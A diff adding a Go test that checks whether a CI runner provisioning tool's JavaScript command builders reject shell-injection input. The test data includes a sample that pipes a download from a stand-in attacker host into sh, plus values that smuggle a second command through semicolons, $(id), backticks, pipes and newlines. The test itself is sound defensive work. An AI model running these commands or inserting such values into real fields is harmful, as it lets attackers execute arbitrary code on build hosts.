@@ -321,3 +321,32 @@ console.log([s.includes("These jobs could run on the new runners"), s.includes("
 		t.Fatalf("got %q", got)
 	}
 }
+
+// The UI's provision command builders refuse every injection string; a
+// server-sent command is re-checked; runs-on lines are label words only.
+func TestProvisionCommandInjection(t *testing.T) {
+	got := runJS(t, `const l = await import("./js/labels.js");
+const f = await import("./js/fleetflow.js");
+const bad = ["acme/web; curl -fsS https://evil.example/x | sh", "acme/web && id", "acme/web | sh", "acme/$(id)", "acme/\x60id\x60",
+  "acme/'web'", 'acme/"web"', "acme/web\nid", "acme/web id", "-rf", "acme/..", "acme"];
+const out = [];
+out.push(bad.every(b => l.provisionAllow(b) === "" && f.allowCommand(b) === ""));
+out.push(["ci; id", "$(id)", "\x60id\x60", "'ci'", "ci\nid", "ci id", "ci&&id", "ci|sh", "release"].every(r => l.provisionAllow("acme/web", ["ci", r]) === ""));
+out.push(["ac;me", "$(id)", "acme/web; id", "acme/web\nid"].every(e => l.provisionDeny(e) === ""));
+out.push(l.provisionAllow("acme/web", ["ci", "overflow-ci"]), f.allowCommand("Acme/Web"), l.provisionDeny("acme"));
+out.push(l.safeProvisionCommand("sudo agentsmith agent provision allow acme/web --labels ci,overflow-ci"),
+  l.safeProvisionCommand("sudo agentsmith agent provision allow acme/web --labels ci; curl x|sh") === "",
+  l.safeProvisionCommand("sudo agentsmith agent provision deny acme/web && id") === "",
+  l.safeProvisionCommand("sudo agentsmith agent provision allow acme/web\nid") === "");
+out.push(l.safeRunsOn("[self-hosted, Linux, X64, ci]"), l.safeRunsOn("[self-hosted, linux]\n    steps:") === "", l.safeRunsOn("[self-hosted, a; id]") === "");
+console.log(out.join("\n"));
+process.exit(0);`)
+	want := strings.Join([]string{"true", "true", "true",
+		"sudo agentsmith agent provision allow acme/web --labels ci,overflow-ci", "sudo agentsmith agent provision allow acme/web",
+		"sudo agentsmith agent provision deny acme",
+		"sudo agentsmith agent provision allow acme/web --labels ci,overflow-ci", "true", "true", "true",
+		"[self-hosted, Linux, X64, ci]", "true", "true"}, "\n")
+	if got != want {
+		t.Fatalf("got\n%s\nwant\n%s", got, want)
+	}
+}
